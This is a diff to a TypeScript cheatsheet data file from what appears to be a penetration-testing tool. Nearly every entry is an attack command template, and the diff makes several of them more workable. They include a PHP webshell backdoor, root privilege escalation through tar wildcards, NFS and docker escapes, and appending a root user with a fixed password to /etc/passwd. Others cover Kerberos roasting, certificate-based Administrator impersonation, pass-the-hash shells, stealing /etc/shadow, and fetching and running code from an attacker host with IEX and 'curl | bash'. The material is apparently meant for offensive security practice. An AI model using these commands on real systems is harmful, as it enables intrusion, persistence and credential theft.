@@ -571,7 +628,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Lightweight PHP command execution backdoor for quick web root persistence.',
     commandTemplate: 'echo \'<?php system($_GET["cmd"]); ?>\' > shell.php',
     tags: ['webshell', 'php', 'backdoor'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'attacker'
   },
   {
     id: 'cmd-injection-space-bypass',
@@ -588,17 +646,18 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     id: 'tar-wildcard-privesc',
     title: 'Tar Wildcard Injection Cronjob Exploit',
     category: 'linux-privesc',
-    description: 'Abuse tar wildcard in automated root cronjob to execute arbitrary shell commands via checkpoint.',
-    commandTemplate: 'touch /var/backup/--checkpoint=1 && touch "/var/backup/--checkpoint-action=exec=sh root.sh"',
+    description: "When a root cron job runs `tar` with a wildcard in a folder you can write to, file names become tar options. This makes a SUID copy of bash at /tmp/rb once the job runs; then start it with /tmp/rb -p.",
+    commandTemplate: "echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' > /var/backup/root.sh && touch /var/backup/--checkpoint=1 && touch \"/var/backup/--checkpoint-action=exec=sh root.sh\"",
     tags: ['tar', 'wildcard', 'cron', 'privesc'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'target'
   },
   {
     id: 'nfs-no-root-squash',
     title: 'NFS no_root_squash SUID Binary Exploit',
     category: 'linux-privesc',
-    description: 'Mount vulnerable NFS exported directory locally, compile SUID bash binary, and execute on target.',
-    commandTemplate: 'sudo mount -t nfs {TARGET_IP}:/share /mnt && cp /bin/bash /mnt/rootbash && chmod +s /mnt/rootbash && /mnt/rootbash -p',
+    description: "With no_root_squash, files root writes on the share stay root-owned. Copy the target's own bash onto the share, make it SUID as root from your machine, then run it on the target. Replace /share with the export from `showmount -e`.",
+    commandTemplate: "# On your machine (as root):\nshowmount -e {TARGET_IP}\nsudo mount -t nfs {TARGET_IP}:/share /mnt\n\n# On the target (as your user), inside the exported folder:\ncp /bin/bash /share/rootbash\n\n# On your machine (as root):\nsudo chown root:root /mnt/rootbash && sudo chmod +s /mnt/rootbash\n\n# On the target:\n/share/rootbash -p",
     tags: ['nfs', 'no-root-squash', 'suid', 'privesc'],
     platform: 'Linux'
   },
@@ -609,7 +668,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Spawn privileged docker container mounting host root filesystem to /host.',
     commandTemplate: 'docker run -v /:/host -it alpine chroot /host /bin/bash',
     tags: ['docker', 'escape', 'container', 'privesc'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'target'
   },
   {
     id: 'pspy-process-sniff',
@@ -618,16 +678,18 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Monitor running processes without root permissions to discover transient cronjobs and arguments.',
     commandTemplate: './pspy64 -pf -i 1000',
     tags: ['pspy', 'cron', 'monitoring', 'privesc'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'target'
   },
   {
     id: 'writable-passwd-root',
     title: 'Writable /etc/passwd New Root User Injection',
     category: 'linux-privesc',
-    description: 'Generate password hash and append a new user with UID 0 (root) to writable /etc/passwd.',
-    commandTemplate: 'echo "toor:$(openssl passwd -1 -salt evil Password123!):0:0:root:/root:/bin/bash" >> /etc/passwd',
+    description: "Append a UID 0 user `zb` with password `zerobox` to a writable /etc/passwd, then switch to it.",
+    commandTemplate: "echo \"zb:$(openssl passwd -1 -salt zb zerobox):0:0:root:/root:/bin/bash\" >> /etc/passwd && su zb",
     tags: ['passwd', 'root', 'misconfig', 'privesc'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'target'
   },
 
   // =================== ADDITIONAL WINDOWS & ACTIVE DIRECTORY ===================
@@ -636,27 +698,30 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     title: 'Impacket GetNPUsers (AS-REP Roasting)',
     category: 'active-directory',
     description: 'Query users with DONT_REQ_PREAUTH set to retrieve crackable Kerberos AS-REP hashes without creds.',
-    commandTemplate: 'impacket-GetNPUsers {DOMAIN}/ -usersfile users.txt -dc-ip {TARGET_IP} -format hashcat -outputfile asreproast.hashes',
+    commandTemplate: "impacket-GetNPUsers {DOMAIN}/ -usersfile users.txt -dc-ip {TARGET_IP} -format hashcat -outputfile asreproast.hashes",
     tags: ['impacket', 'asrep', 'kerberos', 'active-directory'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'attacker'
   },
   {
     id: 'certipy-find',
     title: 'Certipy AD CS Vulnerable Template Enumeration',
     category: 'active-directory',
     description: 'Find vulnerable Active Directory Certificate Services templates (ESC1-ESC13).',
-    commandTemplate: 'certipy find -u {USER}@{DOMAIN} -p "{PASSWORD}" -dc-ip {TARGET_IP} -vulnerable -stdout',
+    commandTemplate: "certipy find -u {USER}@{DOMAIN} -p \"{PASSWORD}\" -dc-ip {TARGET_IP} -vulnerable -stdout",
     tags: ['certipy', 'adcs', 'certificates', 'active-directory'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'attacker'
   },
   {
     id: 'certipy-req-esc1',
     title: 'Certipy ESC1 Administrator Impersonation',
     category: 'active-directory',
-    description: 'Request certificate as Administrator using vulnerable ESC1 template allowing SAN specification.',
-    commandTemplate: 'certipy req -u {USER}@{DOMAIN} -p "{PASSWORD}" -dc-ip {TARGET_IP} -ca {CA_NAME} -template ESC1_Template -upn Administrator@{DOMAIN}',
+    description: "Request a certificate as Administrator through an ESC1 template (one that lets you set the subject). Take the CA and template names from `certipy find`.",
+    commandTemplate: "certipy req -u {USER}@{DOMAIN} -p \"{PASSWORD}\" -dc-ip {TARGET_IP} -ca {CA_NAME} -template {TEMPLATE} -upn administrator@{DOMAIN}",
     tags: ['certipy', 'esc1', 'impersonation', 'active-directory'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'attacker'
   },
   {
     id: 'impacket-wmiexec-pth',
@@ -665,7 +730,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Execute semi-interactive commands over WMI using NTLM hash without knowing plaintext password.',
     commandTemplate: 'impacket-wmiexec -hashes :{NTLM_HASH} {USER}@{TARGET_IP}',
     tags: ['impacket', 'wmiexec', 'pth', 'lateral-movement'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'attacker'
   },
   {
     id: 'impacket-psexec-pth',
@@ -674,7 +740,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Spawn SYSTEM service shell on target using NTLM hash over SMB port 445.',
     commandTemplate: 'impacket-psexec -hashes :{NTLM_HASH} Administrator@{TARGET_IP}',
     tags: ['impacket', 'psexec', 'pth', 'windows'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'attacker'
   },
   {
     id: 'winpeas-powershell',
@@ -683,7 +750,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Execute WinPEAS privilege escalation scanner directly in memory via WebClient.',
     commandTemplate: 'powershell -ep bypass -c "IEX(New-Object Net.WebClient).DownloadString(\'http://{LHOST}:8000/winPEAS.ps1\')"',
     tags: ['winpeas', 'privesc', 'powershell', 'windows'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'target'
   },
   {
     id: 'always-install-elevated',
@@ -692,16 +760,18 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Verify if MSI packages run with elevated SYSTEM permissions via registry keys.',
     commandTemplate: 'reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated & reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated',
     tags: ['alwaysinstallelevated', 'msi', 'privesc', 'windows'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'target'
   },
   {
     id: 'unquoted-service-paths',
     title: 'Unquoted Service Path Enumeration',
     category: 'active-directory',
-    description: 'Detect auto-starting Windows services with unquoted executable paths containing spaces.',
-    commandTemplate: 'wmic service get name,displayname,pathname,startmode | findstr /i "Auto" | findstr /i /v "C:\\Windows\\\\" | findstr /i /v """',
+    description: "Find auto-start services whose path has a space and no quotes. wmic is removed on recent Windows 11, so the PowerShell line is the fallback.",
+    commandTemplate: "wmic service get name,pathname,startmode | findstr /i \"Auto\" | findstr /i /v \"C:\\Windows\\\\\" | findstr /i /v \"\"\"\n\n# PowerShell (works without wmic):\nGet-CimInstance Win32_Service | Where-Object { $_.StartMode -eq 'Auto' -and $_.PathName -notmatch '^\"' -and $_.PathName -match ' ' -and $_.PathName -notmatch '^C:\\\\Windows' } | Select-Object Name,PathName",
     tags: ['unquoted-service', 'wmic', 'privesc', 'windows'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'target'
   },
   {
     id: 'godpotato-privesc',
@@ -710,7 +780,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Abuse SeImpersonatePrivilege on Windows Server 2012-2022 via DCOM/RPC reflection.',
     commandTemplate: 'GodPotato-NET4.exe -cmd "cmd.exe /c whoami"',
     tags: ['godpotato', 'seimpersonate', 'potato', 'privesc'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'target'
   },
   {
     id: 'printspoofer-privesc',
@@ -719,7 +790,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Elevate from service account to SYSTEM via print spooler named pipe reflection.',
     commandTemplate: 'PrintSpoofer64.exe -i -c cmd',
     tags: ['printspoofer', 'seimpersonate', 'named-pipe', 'privesc'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'target'
   },
 
   // =================== ADDITIONAL PIVOTING & LATERAL MOVEMENT ===================
@@ -727,28 +799,31 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     id: 'proxychains-nmap',
     title: 'Proxychains TCP Full Connect Nmap Scan',
     category: 'pivoting',
-    description: 'Route Nmap port scan through SOCKS proxy tunnel to scan internal networks.',
-    commandTemplate: 'proxychains4 -q nmap -sT -Pn -p 21,22,80,445,3389,8080 172.16.1.10',
+    description: "Scan an internal host through a SOCKS proxy (Chisel or ssh -D on 127.0.0.1:1080, set in /etc/proxychains4.conf as `socks5 127.0.0.1 1080`). Only full TCP connect scans work through a proxy. Set Target IP to the internal host.",
+    commandTemplate: "proxychains4 -q nmap -sT -Pn -n --top-ports 100 {TARGET_IP}",
     tags: ['proxychains', 'pivot', 'nmap', 'socks'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'netsh-portproxy',
     title: 'Netsh Native Windows Port Forwarding',
     category: 'pivoting',
-    description: 'Forward incoming traffic on Windows host to another internal machine without extra binaries.',
-    commandTemplate: 'netsh interface portproxy add v4tov4 listenport=8080 listenaddress=0.0.0.0 connectport=80 connectaddress=192.168.1.50',
+    description: "Forward a port on a Windows pivot host to an internal machine with no extra tools. Needs an administrator shell. Set Target IP to the internal machine.",
+    commandTemplate: "netsh interface portproxy add v4tov4 listenport=8080 listenaddress=0.0.0.0 connectport=80 connectaddress={TARGET_IP}\nnetsh advfirewall firewall add rule name=\"zb-8080\" dir=in action=allow protocol=TCP localport=8080\nnetsh interface portproxy show all\n\n# Remove when done:\nnetsh interface portproxy delete v4tov4 listenport=8080 listenaddress=0.0.0.0\nnetsh advfirewall firewall delete rule name=\"zb-8080\"",
     tags: ['netsh', 'portproxy', 'pivot', 'windows'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'target'
   },
   {
     id: 'ssh-reverse-forward',
-    title: 'SSH Reverse Remote Forwarding (-R)',
+    title: "SSH Remote Port Forwarding (-R)",
     category: 'pivoting',
-    description: 'Expose local port or listener on compromised host back to attacker machine.',
-    commandTemplate: 'ssh -R {LPORT}:127.0.0.1:80 {USER}@{LHOST} -N',
+    description: "Run on the target to publish one of its local-only ports (here 80) on your machine at 127.0.0.1:9999. Needs an SSH server on your machine; use a throwaway user (replace kali) and stop it afterwards.",
+    commandTemplate: "ssh -N -R 9999:127.0.0.1:80 kali@{LHOST}",
     tags: ['ssh', 'reverse-forward', 'tunnel', 'pivot'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'target'
   },
 
   // =================== ADDITIONAL FILE TRANSFERS ===================
@@ -766,18 +841,20 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     title: 'Base64 Binary Reconstruct (Windows PowerShell)',
     category: 'file-transfer',
     description: 'Reconstruct Base64 string back into executable binary on target Windows machine.',
-    commandTemplate: '[IO.File]::WriteAllBytes("C:\\Temp\\tool.exe", [Convert]::FromBase64String("BASE64_STRING"))',
+    commandTemplate: "[IO.File]::WriteAllBytes(\"C:\\Windows\\Temp\\tool.exe\", [Convert]::FromBase64String(\"BASE64_STRING\"))",
     tags: ['base64', 'powershell', 'transfer', 'windows'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'target'
   },
   {
     id: 'smb-netuse',
     title: 'SMB Share Drive Mount & Copy (Windows)',
     category: 'file-transfer',
     description: 'Mount remote attacker SMB share as network drive letter and copy tools.',
-    commandTemplate: 'net use Z: \\\\{LHOST}\\share /user:guest "" && copy Z:\\tool.exe C:\\Temp\\tool.exe',
+    commandTemplate: "net use Z: \\\\{LHOST}\\share /user:zb zb && copy Z:\\tool.exe C:\\Windows\\Temp\\tool.exe",
     tags: ['smb', 'net-use', 'transfer', 'windows'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'target'
   },
   {
     id: 'scp-download',
@@ -786,7 +863,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Download looted databases or shadow files from compromised host over SSH.',
     commandTemplate: 'scp -P 22 {USER}@{TARGET_IP}:/etc/shadow ./loot_shadow.txt',
     tags: ['scp', 'ssh', 'loot', 'download'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'netcat-file-send',
@@ -804,6 +882,7 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Download and pipe shell scripts straight into memory without touching disk.',
     commandTemplate: 'curl -sSL http://{LHOST}:8000/script.sh | bash',
     tags: ['curl', 'bash', 'stager', 'in-memory'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'target'
   }
 ];
